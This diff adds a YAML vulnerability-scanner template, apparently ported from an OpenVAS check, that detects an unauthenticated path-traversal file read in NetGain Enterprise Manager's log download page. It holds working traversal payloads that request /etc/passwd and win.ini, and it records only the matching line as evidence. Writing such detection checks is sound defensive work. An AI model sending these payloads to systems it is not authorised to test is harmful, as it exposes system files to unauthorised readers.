@@ -1,0 +1,124 @@
+# NetGain Enterprise Manager — unauthenticated file download via log/download_do.jsp
+#
+# The log download page /u/jsp/log/download_do.jsp can be reached without logging in and builds the
+# path of the file it returns from the "filename" form field, so "../" sequences read arbitrary files.
+#
+# Detection (QoD 75):
+#   1. POST /u/jsp/log/download_do.jsp with filename=../../../../../etc/passwd (Linux) or
+#      filename=../../../../../windows/win.ini (Windows): the reply must contain a passwd root line
+#      ("root:...:0:0") or the win.ini section "[fonts]"/"[extensions]".
+#   2. Control: the same request for a random absent file must not return that marker, so a server
+#      that answers every request with the same content is not reported.
+# Only the matching line is recorded, never the file body. Read-only: POST requests that return a file.
+#
+# No CVE is assigned; CVSS is left at the heuristic value of the issue.
+#
+# Ported from OpenVAS/Greenbone NVT 2017/gb_netgain_auth_bypass.nasl (GPL-2.0-only).
+# Improvement over the NASL: adds the 200 status check and the absent-file control.
+uid: 4db38a89-8d82-42b0-9f36-595a51f08b88
+name: "NetGain Enterprise Manager download_do.jsp file disclosure"
+description: |
+  The log download page /u/jsp/log/download_do.jsp of NetGain Enterprise Manager can be reached without
+  authentication and follows "../" sequences in its "filename" form field. The check posts a traversal
+  for /etc/passwd and for windows/win.ini and reports the server when a reply contains the root account
+  line or the win.ini section header. The same request for a random absent file must not return the
+  marker, so a server that answers every request alike is not reported. Only the matching line is recorded.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [netgain, path-traversal, auth-bypass, file-read]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+# references: none public
+  # OpenVAS/Greenbone NASL 2017/gb_netgain_auth_bypass.nasl (GPL-2.0-only)
+
+steps:
+  - id: init-lin
+    action: set_var
+    var_name: lin
+    var_value: {status: 0, body: null}
+
+  - id: init-win
+    action: set_var
+    var_name: win
+    var_value: {status: 0, body: null}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: null}
+
+  - id: gen
+    action: script
+    store_as: rnd
+    code: |
+      #{ name: "noctis" + rand_str(10) }
+
+  - id: lin
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: "/u/jsp/log/download_do.jsp"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "filename=../../../../../etc/passwd"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: lin
+
+  - id: win
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: "/u/jsp/log/download_do.jsp"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "filename=../../../../../windows/win.ini"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: win
+
+  - id: ctl
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: "/u/jsp/log/download_do.jsp"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "filename=../../../../../etc/{{rnd.name}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: ctl
+
+  - id: check
+    action: script
+    code: |
+      let bl = if type_of(lin.body) == "string" { lin.body } else { "" };
+      let bw = if type_of(win.body) == "string" { win.body } else { "" };
+      let bc = if type_of(ctl.body) == "string" { ctl.body } else { "" };
+      let m = eregmatch("(root:[^:\\n]*:0:0[^\\n]*)", bl);
+      let line = if lin.status == 200 && m.len() > 1 { m[1] } else { "" };
+      let w = if win.status == 200 && ereg("\\[(fonts|extensions)\\]", bw) { "[win.ini]" } else { "" };
+      let ctl_clean = ctl.status > 0 && !ereg("root:[^:\\n]*:0:0", bc) && !ereg("\\[(fonts|extensions)\\]", bc);
+      let found = if line != "" { line } else { w };
+      #{ ok: found != "" && ctl_clean, found: found }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "NetGain Enterprise Manager download_do.jsp file disclosure"
+        description: "A POST to /u/jsp/log/download_do.jsp with a ../ sequence in the filename field returned the content of a system file without authentication, while the same request for a random absent file did not."
+        remediation: "Install the vendor's update, and restrict access to the NetGain web interface to trusted hosts."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "POST /u/jsp/log/download_do.jsp filename=../../../../../<system file> returned: {{res.found}}"
